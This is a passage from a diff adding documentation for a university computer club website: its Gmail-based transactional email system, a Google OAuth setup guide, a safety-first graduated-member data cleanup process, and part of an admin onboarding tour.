+or Student ID and event details; rejection and OTP previews show the other
+transactional message types.
+
+<table style="width:100%; border:0; table-layout:fixed; page-break-inside:auto;">
+<tbody>
+<tr>
+<td style="width:50%; border:0; text-align:center; vertical-align:top; padding:4pt;">
+<strong>Membership confirmation</strong><br>
+<img src="screenshots/membership-email-check.png" alt="Membership confirmation email with Club ID and verification QR" style="display:block; width:auto; max-width:100%; max-height:85mm; object-fit:contain; margin:5pt auto;">
+</td>
+<td style="width:50%; border:0; text-align:center; vertical-align:top; padding:4pt;">
+<strong>Paid event confirmation</strong><br>
+<img src="screenshots/event-email-confirmation.png" alt="Paid event registration confirmation email" style="display:block; width:auto; max-width:100%; max-height:85mm; object-fit:contain; margin:5pt auto;">
+</td>
+</tr>
+<tr>
+<td style="width:50%; border:0; text-align:center; vertical-align:top; padding:4pt;">
+<strong>Free event confirmation</strong><br>
+<img src="screenshots/event-email-confirmation-free.png" alt="Free event registration confirmation email" style="display:block; width:auto; max-width:100%; max-height:85mm; object-fit:contain; margin:5pt auto;">
+</td>
+<td style="width:50%; border:0; text-align:center; vertical-align:top; padding:4pt;">
+<strong>Guest event confirmation</strong><br>
+<img src="screenshots/event-email-confirmation-guest.png" alt="Guest event registration confirmation email" style="display:block; width:auto; max-width:100%; max-height:85mm; object-fit:contain; margin:5pt auto;">
+</td>
+</tr>
+<tr>
+<td style="width:50%; border:0; text-align:center; vertical-align:top; padding:4pt;">
+<strong>Event rejection</strong><br>
+<img src="screenshots/event-email-rejection.png" alt="Event registration rejection email" style="display:block; width:auto; max-width:100%; max-height:85mm; object-fit:contain; margin:5pt auto;">
+</td>
+<td style="width:50%; border:0; text-align:center; vertical-align:top; padding:4pt;">
+<strong>Password reset OTP</strong><br>
+<img src="screenshots/otp-email.png" alt="Password reset one-time passcode email" style="display:block; width:auto; max-width:100%; max-height:85mm; object-fit:contain; margin:5pt auto;">
+</td>
+</tr>
+</tbody>
+</table>
+
+## What sends email (triggers)
+
+| Trigger | Email | Content |
+|---|---|---|
+| Membership fee marked **PAID** (when card already generated) **or** ID card generated (when fee already paid) | Membership confirmation | Member's **Club ID** + inline **QR code** (same verification URL as the printed card) + validity date |
+| Admin **ticks** a registration's payment (check-in page) | Event confirmation | That event's confirmation template (or club default) |
+| Admin or **executive** (password-confirmed) clicks **Reject** on a registration | Event rejection | That event's rejection template (or club default) |
+| Admin submits **Forgot password** (login page / My Account link) with their NDUB email | Password-reset OTP | Branded **6-digit one-time code**, digit-by-digit; **valid 2 minutes**, single use (email type `password_reset`) |
+| Super Admin creates an admin account (Admin Users) | Admin welcome / activation | Login link carrying the 7-day activation token, plus the account's **display role** — the custom role name when one was set, otherwise Admin / Executive / Super Admin (email type `admin_welcome`) |
+
+Key properties:
+
+- **Exactly one automatic email** per member/registration and type.
+  Re-printing a card, undoing + re-ticking a payment, or double-submits do
+  NOT resend (server-side guard keyed on the business record).
+- **Manual resend** is an explicit admin action (envelope/plane icons in
+  the admin tables) and is recorded like every attempt.
+- **Email failure never reverses the business action** — the payment stays
+  confirmed, the rejection stays rejected. The failure is shown in the
+  admin UI and can be retried.
+- The **ID-card PDF never exists on the server** (cards are printed from
+  the admin browser), so the email carries the Club ID + QR instead of a
+  PDF. The QR reuses the exact same verification credential as the printed
+  card.
+- The admin welcome email shows the account's **custom role name** (set by a
+  Super Admin) in its subject and role line, falling back to the canonical
+  Admin / Executive / Super Admin label when none is set. This is display
+  text only — authorization always uses the stored role.
+
+## Architecture
+
+```
+functions/lib/gmail.js    OAuth refresh, MIME builder, sender, template
+                          rendering + sanitizer, defaults, D1 logging
+functions/lib/qr.js       QR matrix (vendored MIT lib) -> PNG data URL
+functions/api/[[path]].js triggers + /api/admin/email/* routes
+migrations/2026-09-30-email-system.sql
+migrations/2026-10-01-remove-email-log-panel.sql  panel-only removal
+```
+
+Storage:
+
+- `app_config` — the refresh token, AES-GCM encrypted (`GMAIL_ENCRYPTION_KEY`),
+  plus short-lived OAuth state nonces. Plaintext secrets never touch the DB.
+- `event_email_templates` — one row per event: confirm/reject subject, HTML
+  and plain text. Events never overwrite each other's content.
+- `email_log` — one row per attempt: type, ref, recipient, status
+  (`pending`/`sent`/`failed`), Gmail message ID, safe error, attempts.
+  Full bodies are not stored. **Since 2026-10-01** the Admin → Users viewing
+  panel is gone, but the table stays: it powers the send-dedup guards and the
+  per-row status badges, and rows older than 90 days are pruned
+  automatically (storage stays bounded).
+
+The API also **self-heals** these tables at boot (same pattern as the RSVP
+tables), so deploying the code is enough; still run the migration for a
+formal production schema.
+
+## API routes (all admin-authenticated)
+
+| Route | Purpose |
+|---|---|
+| `GET /api/admin/email/status` | connection health (no secrets returned) |
+| `GET /api/admin/email/google/start` | build Google consent URL (super admin) |
+| `GET /api/admin/email/google/callback` | OAuth redirect target; stores encrypted refresh token |
+| `POST /api/admin/email/disconnect` | remove stored token (super admin) |
+| `POST /api/admin/email/test-send` | sample email via the production path (super admin) |
+| `GET/PUT /api/admin/email/templates/<eventId>` | load/save a event's email content |
+| `GET /api/admin/email/defaults` | the raw club default templates (`{{variables}}` intact), no event needed |
+| `POST /api/admin/email/templates/<eventId>/preview` | render with sample data |
+| `POST /api/admin/email/templates/<eventId>/test-send` | send saved templates to one address (super admin) |
+| `POST /api/admin/email/resend` | explicit resend `{type, ref_type, ref_id}` |
+| `GET /api/admin/email/latest` / `recent` | status badge / recent-attempt log |
+
+Automatic triggers live on existing routes: `PATCH /api/admin/membership/:id`
+(actions `payment` and `edit id_card_status:'generated'`), `POST
+/api/admin/events/:id/rsvps/:rid/pay` (confirm) and `POST
+/api/admin/events/:id/rsvps/:rid/reject` (admins directly; executives must
+confirm their own password — see the check-in guide).
+
+## Editing event email content
+
+**Events → Manage (an event) → Registration Emails** (the same section is in
+**Post New Event**): two tabs (payment confirmed / rejected), each with
+subject, HTML body and plain-text body.
+
+All three boxes are **prefilled with the club default template**, with its
+`{{variables}}` intact — generated by `defaultEventEmailTemplate()`, i.e. the
+same builder the real send uses, so the editor can never drift from what is
+actually delivered. Edit any box and press **Preview** to see it rendered
+with sample data; the preview opens in its own dialog, so closing it leaves
+the form and your typing untouched.
+
+Variables:
+
+```
+{{student_name}} {{student_email}} {{club_id}} {{event_name}} {{event_date}}
+{{event_time}} {{event_venue}} {{event_code}} {{event_url}}
+{{event_description}} {{registration_id}} {{pay_fee}} {{pay_channel}}
+{{pay_txn}} {{payment_status}} {{club_name}} {{club_email}}
+```
+
+Variables are resolved **server-side** from the database record; values are
+HTML-escaped; admin HTML is sanitized (scripts, event handlers, iframes,
+`url()`/`@import`/`expression()` CSS and unsafe links removed; links
+restricted to club sites, `mailto:`, `tel:`). **Inline styles are kept** —
+they are what makes a club email look like a club email.
+
+A field is saved only when it differs from the default it was prefilled with,
+so an untouched event keeps inheriting the (improving) club default; **clear
+a box to send an explicit empty value and go back to that default**. Each
+field overrides only itself: a custom subject still gets the default body.
+**test-send** is a separate, super-admin-only action.
+
+## Statuses & retries (admin UI)
+
+> 2026-10-01: the **Email Log viewing panel** in Admin → Users (latest 200
+> attempts + "Clear log") was removed. Everything else — the per-row status
+> badges, resend buttons, dedup guards and the `email_log` table — is
+> unchanged; the log now self-prunes after 90 days.
+
+- Membership list: the **Card / Verification** column shows a green
+  envelope (sent) or red "not sent" envelope with a send/retry button.
+  The status is identical for every role — executives see the same badge
+  read-only (no send/retry buttons; those actions are admin-only and the
+  API rejects executive resends with 403).
+- Check-in page: an **Email** badge inside the payment badge per booking
+  with status + resend, and the **Reject** action (🚫) that cancels + emails.
+- Ambiguity: a network timeout after Gmail accepts a message can leave the
+  outcome unknown — the log records a safe error and admins should check
+  the Gmail **Sent folder** before resending (the UI error text says the
+  same). The system never claims exactly-once delivery and never auto-retries.
+
+## Data lifecycle
+
+- **RSVP purge deletes the event's custom email templates** together with
+  its bookings/check-ins (same handler, same transaction batch) — a reset
+  event falls back to the default templates until reconfigured.
+- `security_log` grows forever; it is clearable from the Admin Users page
+  (super admin + password) and the clear is audit-logged. `email_log` needs
+  no manual clear anymore — rows older than 90 days are pruned automatically.
+
+## Deployment
+
+1. Apply `migrations/2026-09-30-email-system.sql` (or deploy; the API
+   self-heal creates the same tables).
+2. Follow the [Gmail OAuth setup guide](10-NDUBCC_Gmail_API_Google_OAuth_Setup.md)
+   for Cloudflare secrets and the Google callback URI.
+3. Deploy, then use Email Settings → **Connect Gmail** → **Send a test email**.
+
+## Changing the club sender email
+
+Every automation email is sent **as** the Google account that granted the
+`gmail.send` consent — Gmail does not let the API use an arbitrary From
+header. Updating `GMAIL_FROM_EMAIL` alone is not enough; replace the stored
+authorization too, or Gmail returns a `From address must match the
+authenticated user`-type error.
+
+What is bound where:
+
+| Piece | Stored in | On a sender change |
+|---|---|---|
+| From address / display name | `GMAIL_FROM_EMAIL` / `GMAIL_FROM_NAME` secrets | **Update** to the new mailbox |
+| Send authorization (refresh token) | `app_config` key `gmail_refresh_token`, AES-GCM-encrypted with `GMAIL_ENCRYPTION_KEY` | **Re-issue**: disconnect, then reconnect as the new account |
+| OAuth client | `GMAIL_OAUTH_CLIENT_ID` / `GMAIL_OAUTH_CLIENT_SECRET` | **Keep** — reusable for any account added as a consent-screen test user |
+| Token encryption key | `GMAIL_ENCRYPTION_KEY` | **Keep** — it decrypts the stored token |
+
+Migration checklist (super admin + whoever owns the Google accounts):
+
+1. If the Google app is still in **Testing** mode, add the new address as
+   a test user in the OAuth consent screen.
+2. Update `GMAIL_FROM_EMAIL` and, if needed, `GMAIL_FROM_NAME` in Cloudflare
+   and local `.dev.vars`.
+3. In Email Settings, disconnect the old sender, revoke the NDUBCC app
+   inside the old Google account, then connect as the new sender. This
+   replaces the encrypted refresh token in `app_config`.
+4. Send a test email and verify the From address. Then test one membership
+   and one event trigger before relying on the new sender.
+
+Notes:
+
+- **Aliases:** a verified *"Send mail as"* alias may allow the old address
+  to remain as From without reconnecting. Disconnecting/reconnecting as
+  above remains the recommended clean migration.
+- **Code spots that hardcode the old address** must be updated in the same
+  change (search the repo for `computerclub.ndub@gmail.com`):
+  `functions/lib/gmail.js` (last-resort From fallback + default footer tip),
+  `functions/api/[[path]].js` (`replyTo` on automatic sends and the
+  `{{club_email}}` default in template variables / preview), plus
+  display-only site content (`contact.html`, `assets/footer.html`,
+  `admin/committee.html`, `admin/bulk-idcard.html`). Until the code spots
+  are updated, custom templates using `{{club_email}}` render the old
+  address and replies go to the old inbox.
+- **Nothing else migrates**: `email_log` rows store no sender address, and
+  per-event templates are content only — they keep working untouched.
+- The new account inherits the usual constraints: ~500 sends/day and
+  7-day refresh tokens while the app stays in Testing mode.
+
+## Known limitations
+
+- Gmail sending limits apply (~500/day for consumer accounts).
+- Refresh tokens in testing-mode consent screens can expire after 7 days —
+  publish the app or reconnect when `invalid_grant` appears.
+- Gmail and D1 cannot share a transaction; the design accepts at-least-once
+  **manual** semantics with an idempotent automatic path.
+- Executives run the door: they can tick payments, **reject a registration
+  (after confirming their own password)**, **confirm a refund (also
+  password-attested)** and trigger/resend the confirm / reject / refund
+  emails for an event registration. Membership resends stay admin-only.
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-10"></a>
+
+# Source document 10: `docs/10-NDUBCC_Gmail_API_Google_OAuth_Setup.md`
+
+# Gmail API + Google OAuth 2.0 Setup
+
+Complete guide to connect `computerclub.ndub@gmail.com` as the club's automated email sender for the NDUBCC website (Gmail API + Google OAuth 2.0 + Cloudflare Worker/Pages).
+
+**Time:** ~15 minutes. **Who:** one person with access to the club Google account and the Cloudflare dashboard.
+
+> **Never paste the client secret, refresh token or any generated key into chat, email, issues or commits.** Secrets live only in Cloudflare secrets (or the local gitignored `.dev.vars`).
+
+---
+
+## 1. How it works
+
+The Worker uses a Google OAuth **refresh token** to obtain a short-lived access token, then calls the Gmail API to send email from the club account. Students do not sign in with Google and do not authorize anything. This OAuth app is only for sending mail through the club Gmail account; it is not student Google Sign-In.
+
+- **Membership flow:** admin confirms payment → existing ID-card generation → confirmation email is sent to the student's verified email.
+- **Event flow:** admin confirms/rejects payment → the event's email template is loaded → the appropriate message is sent to the registration email.
+
+
+---
+
+## 2. Create / select the Google Cloud project
+
+1. Open <https://console.cloud.google.com/>.
+2. Create a project (e.g. `NDUBCC Website`) or select the existing `ndubcc` project (or a project dedicated to this website).
+3. Make sure you are working in the intended project before enabling APIs or creating credentials. The OAuth client for email must live in the **same project** where the Gmail API is enabled.
+
+## 3. Enable the Gmail API
+
+1. In the selected project, open **APIs & Services → Library**.
+2. Search for **Gmail API**.
+3. Open it and click **Enable**.
+
+## 4. Configure the OAuth consent screen
+
+1. Open **Google Auth Platform → OAuth consent screen** (or **APIs & Services → OAuth consent screen**; console wording varies).
+2. App name: `NDUB Computer Club`; user-support email and developer contact email: the club email.
+3. Audience: **Internal** is not available for personal Gmail accounts — use **External / Testing** and add `computerclub.ndub@gmail.com` as a **test user**.
+4. Review Google's publishing and verification requirements. Google may display an unverified-app warning or impose requirements based on the app audience and scopes. Do not blindly bypass warnings. With only the `gmail.send` scope and testing mode, no verification survey is required for the club's own use.
+
+## 5. Scopes — minimum only
+
+The implementation requests exactly one scope:
+
+```text
+https://www.googleapis.com/auth/gmail.send
+```
+
+This grants permission to send mail only. No broader mailbox access (such as `https://mail.google.com/`) is requested or needed, and should not be requested unless the implementation has a documented need.
+
+## 6. Create the OAuth client (Web application)
+
+A **Web application** client is required because the site runs a server-side callback route.
+
+1. **Google Auth Platform → Clients → Create client → Web application** (or **APIs & Services → Credentials → Create OAuth client ID**).
+2. **Authorized redirect URIs** — add BOTH (Google requires an exact match; copy the exact callback route from the implementation):
+
+```text
+https://ndubcc.pages.dev/api/admin/email/google/callback
+http://localhost:8788/api/admin/email/google/callback
+```
+
+3. Save the **Client ID** and **Client Secret** — you will add them as secrets in the next step. Values never go into the repository, frontend code, or a public issue.
+
+## 7. Add the credentials as Cloudflare secrets
+
+From the `Computer-Club/` directory:
+
+```bash
+npx wrangler pages secret put GMAIL_OAUTH_CLIENT_ID     --project-name ndubcc
+npx wrangler pages secret put GMAIL_OAUTH_CLIENT_SECRET --project-name ndubcc
+npx wrangler pages secret put GMAIL_ENCRYPTION_KEY      --project-name ndubcc
+npx wrangler pages secret put GMAIL_FROM_EMAIL          --project-name ndubcc
+npx wrangler pages secret put GMAIL_FROM_NAME           --project-name ndubcc
+```
+
+Enter each value when prompted.
+
+| Secret | Value |
+|---|---|
+| `GMAIL_OAUTH_CLIENT_ID` | the client ID from step 6 |
+| `GMAIL_OAUTH_CLIENT_SECRET` | the client secret from step 6 |
+| `GMAIL_ENCRYPTION_KEY` | any long random string (encrypts the refresh token at rest) — `node -e "console.log(require('crypto').randomBytes(32).toString('hex'))"` |
+| `GMAIL_FROM_EMAIL` | `computerclub.ndub@gmail.com` |
+| `GMAIL_FROM_NAME` | `NDUB Computer Club` |
+
+**Local development:** copy `Computer-Club/.dev.vars.example` to `Computer-Club/.dev.vars` (already gitignored) and fill the same values. Confirm that the local secrets file is in `.gitignore`; never commit real values.
+
+**Notes:**
+
+- The sender name/address are non-sensitive and an implementation may keep them in ordinary variables, but credentials must never be exposed to the browser.
+- An earlier, more generic version of this guide used the names `GOOGLE_CLIENT_ID`, `GOOGLE_CLIENT_SECRET` and `GOOGLE_REFRESH_TOKEN` (with `npx wrangler secret put`) and had you capture the refresh token manually. The current implementation instead uses the `GMAIL_*` names above and obtains/stores the refresh token itself during [Section 8](#8-connect-the-account-one-click), so no `GOOGLE_REFRESH_TOKEN` secret is needed. Use the names the repository's code actually reads.
+
+## 8. Connect the account (one click)
+
+1. Sign in to the admin dashboard as a **super admin** → **My Account**.
+2. **Email Settings → Connect Gmail**.
+3. Google opens → sign in as `computerclub.ndub@gmail.com`.
+4. The consent screen shows **only** "Send email on your behalf" (`gmail.send`). Confirm the permission is limited to sending email, then approve it.
+5. You land back on a "Gmail connected ✅" page. The Worker exchanged the code for a **refresh token** (offline access) and stored it AES-GCM-encrypted in the database. The token is never displayed or logged.
+
+A refresh token is a sensitive credential — do not paste it into any chat, email, or Git.
+
+**Troubleshooting**
+
+- `invalid_grant` during connect: the authorization code is single-use — click **Connect Gmail** again.
+- No consent screen appears / no refresh token returned: remove the existing grant (see [Section 12](#12-revoking--rotating-access)) and connect again so Google re-issues a refresh token (`prompt=consent` and offline access are already sent by the implementation).
+
+## 9. Test before enabling real triggers
+
+Only connect the email service to payment-confirmation actions after the basic test passes.
+
+### 9.1 Basic test email
+
+**Email Settings → Send a test email** (super admin) sends a sample membership email (Club ID + QR) through the exact production code path. Verify:
+
+- token refresh succeeds
+- Gmail API accepts the message
+- the message arrives at a test inbox
+- the sender is `computerclub.ndub@gmail.com`
+- HTML and plain-text parts render and are readable
+- the QR image displays
+
+### 9.2 Membership flow
+
+Use a test application and verify:
+
+1. Approve a test member → mark the fee **PAID** (admin confirms payment).
+2. The existing ID-card generator runs unchanged (open the **ID Card** generator and print once).
+3. The generated ID card (PDF/QR) is available.
+4. The confirmation email with Club ID + QR arrives at the student's verified email.
+5. The content is the correct student's ID card.
+6. Printing again / repeating the confirmation request must **NOT** resend or create another automatic email.
+7. If email fails, payment stays confirmed and the admin can retry.
+
+### 9.3 Event flow
+
+1. Configure the event's email content (**Events → Manage → Registration Emails**): confirmation and rejection subjects/bodies in the admin email editor.
+2. Register a test member + guest (test both member and non-member RSVP registrations).
+3. Tick the payment → confirmation email arrives; **Reject** → rejection email arrives.
+
+Verify that:
+
+- confirmation uses the event's confirmation template; rejection uses the event's rejection template
+- variables such as `{{student_name}}` and `{{event_name}}` render from server-validated records
+- two events can have different content
+- undoing a payment tick does **NOT** resend on re-tick
+- email failure does not reverse the admin's payment decision
+- resend is admin-only and recorded
+
+## 10. Testing / publishing / verification notes
+
+- While the consent screen is in **Testing**, only added test users can authorize, and Google may show an "unverified app" screen — expected for the club's own account; review (not bypass) it.
+- Refresh tokens can expire when: the app is in testing mode (7-day tokens), the password changes, or the grant is revoked.
+- If sending starts failing with `invalid_grant`, reconnect ([Section 8](#8-connect-the-account-one-click)) and consider **Publishing** the app in the consent screen for stable tokens.
+
+## 11. Security checklist
+
+- [ ] Gmail API enabled in the correct Cloud project
+- [ ] OAuth scope limited to `gmail.send`
+- [ ] `computerclub.ndub@gmail.com` authorized
+- [ ] offline access/refresh token configured
+- [ ] client secret and refresh token stored securely (Cloudflare secrets / encrypted in DB)
+- [ ] local secret files ignored by Git
+- [ ] no credentials in frontend bundles or API responses
+- [ ] admin-only template editing and resend
+- [ ] template HTML sanitized and variables escaped
+- [ ] duplicate automatic sends guarded
+- [ ] email failure does not undo payment/registration decisions
+- [ ] logs do not contain tokens or sensitive message bodies
+
+## 12. Revoking / rotating access
+
+- **Revoke:** Google Account → Security → Third-party access → remove the NDUBCC app; then optionally **Disconnect** in Email Settings. Do this if the club no longer wants the application to send email, or if credentials are exposed.
+- **Rotate credentials:** create/recreate the OAuth client credentials, update the Cloudflare secrets ([Section 7](#7-add-the-credentials-as-cloudflare-secrets)), reconnect ([Section 8](#8-connect-the-account-one-click)), and redeploy/restart as required by the project's deployment process. Old refresh tokens die with the client secret.
+- **Club mailbox moves to a new address:** follow the **Changing the club sender email** section in `09-EMAIL_SYSTEM.md` — updating `GMAIL_FROM_EMAIL` alone is not enough; the refresh token must be re-issued by connecting the new account ([Section 8](#8-connect-the-account-one-click)).
+
+## 13. Reference
+
+- [OAuth 2.0 for web-server applications](https://developers.google.com/identity/protocols/oauth2/web-server)
+- [Gmail API authorization and scopes](https://developers.google.com/workspace/gmail/api/auth/scopes)
+- [Gmail API sending guide](https://developers.google.com/workspace/gmail/api/guides/sending)
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-11"></a>
+
+# Source document 11: `docs/11-Graduated-Member-Cleanup.md`
+
+# Graduated Member Cleanup
+
+Automatic, safety-first removal of graduated member records from Cloudflare
+D1 and their files from R2. Built 2026-09-30 per `.temp/task.md`.
+
+> **Data safety beats storage savings.** The system can never delete a record
+> it cannot *prove* belongs to a graduated member. Membership expiry alone is
+> NEVER treated as graduation.
+
+---
+
+## 1. How graduation is determined
+
+The database had no graduation column, so the system adds exactly one:
+
+- **`membership.graduation_year`** — inferred **once, at approval time**,
+  from the admission `semester` already on the application:
+  `admission year + 4` (the standard 4-year program, the same constant the
+  Club ID scheme and the ID-card expiry already use: `IDCARD_VALID_YEARS`).
+  - `Fall-22` → admission 2022 → graduation **2026**
+  - `Spring-26` → admission 2026 → graduation **2030**
+- Unparsable / legacy semesters leave `graduation_year = NULL` — those
+  members can **never** be auto-eligible (fail-safe).
+- A super admin can set the year manually for legacy rows:
+  **Members → open a member → "Mark graduated"** (audited as
+  `cleanup_mark_graduated`).
+
+Why this is safe: graduation here means *the inferred program end year has
+fully passed* — a fact about the STUDENT's degree, not the club card. An
+expired membership (31 Dec of admission+4) and graduation year coincide only
+because both derive from admission; the cleanup additionally requires the
+whole year to pass **plus** the retention period, and never looks at
+`status`/`payment_status`/card expiry as graduation proof.
+
+## 2. Eligibility rule (single source of truth)
+
+`evaluateEligibility(member, cfg)` in `functions/lib/cleanup.js` — the ONLY
+place the rule lives, shared by the manual admin run and the weekly cron:
+
+```
+skip if cleanup_protected = 1          (manual preservation flag)
+skip if cleanup_skipped = 1            (already processed — idempotency)
+skip if graduation_year is NULL        (graduation unprovable)
+skip if status != 'approved'           (pending/rejected are not graduates)
+skip if 31 Dec of graduation year has not fully passed
+skip if retention period (90 days) has not passed since that date
+otherwise → ELIGIBLE
+```
+
+Each run also persists `cleanup_eligible_at` (graduation date + retention)
+on scanned rows, so the admin preview can show a retention countdown even
+before a member becomes eligible.
+
+## 3. Retention period
+
+`GRADUATED_MEMBER_RETENTION_DAYS` (default **90**). Eligibility date =
+31 December of the graduation year + retention days. Configured in
+`wrangler.toml` (Pages, for the manual run) and
+`workers/cleanup-worker/wrangler.toml` (cron).
+
+## 4. Protected members
+
+**`membership.cleanup_protected`** — set via **Members → member →
+"Protect from cleanup"** (super admin only, audited as `cleanup_protect`).
+Protected rows are skipped by every automatic path and are never touched by
+the manual preview either. Intended for current committee members,
+moderators, audit holds and special alumni records. The flag is independent
+of `status`/role — it wins over every other condition.
+
+## 5. D1 records touched per member
+
+| Table | Action | Why |
+|---|---|---|
+| `membership` | **DELETE** | the record being cleaned |
+| `membership_verifications` | **DELETE** (explicit, by `membership_ref`) | QR credentials of the member; never rely on FK cascades (legacy tables may lack them) |
+| `event_rsvps` | **ANONYMIZE** (`membership_ref=NULL`, email/name/ids/contacts/photo cleared, row kept) | event attendance statistics must survive |
+| `event_checkins` | **DETACH** (`membership_ref=NULL`, row kept) | door-scan history + counts survive |
+| `email_log` | **ANONYMIZE** (`recipient=''`, row kept) | delivery history shape survives |
+| `contact_messages`, `security_log` | untouched | unrelated systems |
+
+## 6. R2 objects deleted
+
+Exactly the keys stored on the member row: `form_key`, `photo_key`,
+`signature_key` (typically `members/<CLUB_ID>/...`). Keys are **never
+guessed** from an ID.
+
+**Shared-object protection:** before deleting any key, the service checks
+whether another `membership` row or any `event_rsvps` row still references
+it (member bookings COPY `photo_key` into the RSVP row). A referenced key
+is kept and recorded in `cleanup_log.r2_pending`. On any lookup error the
+object is **kept** (fail-safe).
+
+## 7. Cron schedule
+
+**Weekly, Mondays 03:00 UTC (09:00 Asia/Dhaka)** —
+`workers/cleanup-worker/wrangler.toml`: `crons = ["0 3 * * 1"]`.
+
+Pages Functions cannot register Cron Triggers, so a minimal companion
+Worker (`workers/cleanup-worker/`, at the repo root OUTSIDE the Pages
+output) owns the schedule and calls the **same shared service**
+(`Computer-Club/functions/lib/cleanup.js`, copied into the Worker folder by
+`workers/cleanup-worker/build.sh` before deploy). It binds the existing D1
+and R2 by ID — no new database or bucket.
+
+## 8. Batch size
+
+`GRADUATED_MEMBER_CLEANUP_BATCH_SIZE` (default **25**, hard cap 50). One
+scan queries at most 2000 candidate rows with an explicit column list
+(indexed on `cleanup_skipped`/`cleanup_protected`/`status` — no `SELECT *`),
+then processes at most one batch per run. A member that fails does not stop
+the batch.
+
+## 9. Dry-run configuration
+
+`GRADUATED_MEMBER_CLEANUP_DRY_RUN` — **default `"true"` everywhere.**
+Dry runs delete nothing: they evaluate the rule, count what *would* be
+deleted (D1 rows per table, R2 keys) and write a `dry_run` audit row. Only
+after the dry-run reports (delivered to the admin Messages inbox) look
+correct should the var be flipped to `"false"` in
+`workers/cleanup-worker/wrangler.toml` and the Worker redeployed.
+
+## 10. Manual cleanup process (admin UI/API)
+
+Super admin only (existing `requireAuth('super_admin')` + security-log
+audit; no new auth system):
+
+| Route | Purpose |
+|---|---|
+| `GET /api/admin/cleanup/preview` | eligible members, retention dates, per-member dependent counts, R2 keys, dry-run flag |
+| `POST /api/admin/cleanup/run` `{dry_run?}` | one batch through the shared service (rate-limited 5/10 min); body `{dry_run:true}` forces a preview run |
+| `GET /api/admin/cleanup/log` | latest 200 `cleanup_log` audit rows |
+
+Plus per-member controls on the Members page:
+**Protect from cleanup** and **Mark graduated** (super admin).
+The manual run posts its report to the admin Messages inbox like the cron.
+
+## 11. Failure handling
+
+- **R2 delete fails** → the member's D1 record is **NOT deleted** (the DB
+  is the only map of what files exist). `cleanup_log` phase `failed` with
+  the pending keys.
+- **D1 delete fails after R2 deletions** → phase `failed`/`partial`, the
+  audit row records exactly which keys were already removed; a retry only
+  re-attempts objects that still exist (deletes are idempotent; missing
+  objects are treated as success).
+- **Shared R2 key** → phase `partial`: member row deleted, referenced
+  object kept (still used elsewhere — nothing dangles).
+- One member's failure never aborts the batch; every failure is recorded
+  (concise reason, no stack traces).
+
+## 12. Recovery process
+
+- Deletion is irreversible by design — recovery relies on backups:
+  `npx wrangler d1 export ndubcc-db --remote --output backup.sql`
+  (take one before flipping dry-run off; keep the existing backup routine).
+- `cleanup_log` preserves club_id / student_id identifiers so a restore can
+  be targeted.
+- To re-process a member that was skipped: clear
+  `membership.cleanup_skipped` (the flag exists precisely so repeated runs
+  never corrupt data).
+
+## 13. How to disable automatic cleanup
+
+Set `GRADUATED_MEMBER_CLEANUP_ENABLED = "false"` in
+`workers/cleanup-worker/wrangler.toml` and redeploy the Worker
+(`cd workers/cleanup-worker && npx wrangler deploy`). The cron then does
+nothing; manual super-admin runs remain available.
+
+## 14. How to verify it is working
+
+1. Weekly **system message** in **Admin → Messages** (purple "System"
+   cards): scanned / eligible / cleaned / skipped / failed / R2 + D1 counts.
+2. `GET /api/admin/cleanup/log` (or the dry-run preview) for per-member
+   audit rows.
+3. `security_log` events: `cleanup_run`, `cleanup_protect`,
+   `cleanup_mark_graduated`.
+
+## Environment variables
+
+| Var | Default | Meaning |
+|---|---|---|
+| `GRADUATED_MEMBER_CLEANUP_ENABLED` | `true` | master switch (cron + manual) |
+| `GRADUATED_MEMBER_CLEANUP_DRY_RUN` | **`true`** | no deletions while true |
+| `GRADUATED_MEMBER_RETENTION_DAYS` | `90` | retention after graduation |
+| `GRADUATED_MEMBER_CLEANUP_BATCH_SIZE` | `25` | members per run (cap 50) |
+
+## Deployment
+
+```bash
+# 1. Schema (or rely on the API self-heal; migration is the formal path):
+npx wrangler d1 execute ndubcc-db --remote --file migrations/2026-09-30-graduated-cleanup.sql
+
+# 2. Deploy the Pages project as usual (API routes + admin UI).
+
+# 3. Deploy the cron Worker (once):
+bash workers/cleanup-worker/build.sh && cd workers/cleanup-worker && npx wrangler deploy
+
+# 4. Keep DRY_RUN=true for at least one weekly cycle; verify the reports
+#    in Admin → Messages; only then set DRY_RUN=false and redeploy.
+```
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-12"></a>
+
+# Source document 12: `docs/12-ONBOARDING_TOUR.md`
+
+# Admin Panel — Onboarding Tour
+
+A built-in, role-aware guided tour for every page of the admin dashboard.
+No external libraries, no network calls — the whole engine lives in
+`Computer-Club/admin/admin.js` as the `NDUBTour` module (~350 lines).
+
+```
+admin/admin.js            NDUBTour engine + per-page scripts (the only file)
+```
+
+## What the user sees
+
+| Moment | What happens |
+|---|---|
+| First visit to a page | A small **welcome modal** ("Welcome to NDUBCC Admin") offers the tour — *Start tour* or *Not now*. Offered once per page. |
+| Any time after | The **(?) button in the topbar** (with a pulsing brand dot) replays the current page's tour. |
+| During the tour | A **frosted-glass overlay** spotlights the target: everything else gets a faint tint + soft blur (the target itself stays crisp), with a pulsing brand-colored ring. The **tooltip card** explains the target and **glides** between steps with a spring-easing transform. |
+| Ending | *Finish* on the last step shows a toast reminding about the (?) button; *Skip* exits silently. |
+
+Controls: **Next / Back / Skip** buttons, **← / →** keys, **Esc** to skip,
+click on the dimmed area to advance. The target auto-scrolls into view.
+
+## Key properties
+
+### Theme adoption (by design, not a toggle)
+Every color comes from the active skin's CSS custom properties with safe
+fallbacks: `--surface`, `--surface-2`, `--line`, `--ink`, `--ink-2`,
+`--muted`, `--brand`, `--brand-text`, `--brand-soft`, `--accent`. There are
+**no hardcoded colors** in the tour styles (injected once as
+`<style id="ndubTourCss">`), so the tour automatically matches  all 29 theme
+choices (the built-in Default appearance plus 28 custom skins) and light/dark
+mode.
+
+A `MutationObserver` on `<html>` watches `data-theme` / `data-skin`:
+switching skin (or theme) **mid-tour restyles it live** — no restart needed.
+`prefers-reduced-motion` disables the pulse/float/glide animations.
+
+### Role awareness
+Steps may declare which roles they apply to; the rest are shown to everyone.
+The step list for a page = role filter **∩** targets that actually exist in
+the DOM. Because role-restricted UI (e.g. the executive's membership table)
+never renders its admin-only elements, those steps drop out automatically —
+executives simply get a shorter, accurate tour.
+
+| Page | Everyone | Admin + Super Admin only | Super Admin only |
+|---|---|---|---|
+| Dashboard | stats, sidebar | analytics, recent apps, push | — |
+| Membership | tabs, search, batch | export CSV/XLSX | — |
+| My Account | password, profile | — | email settings |
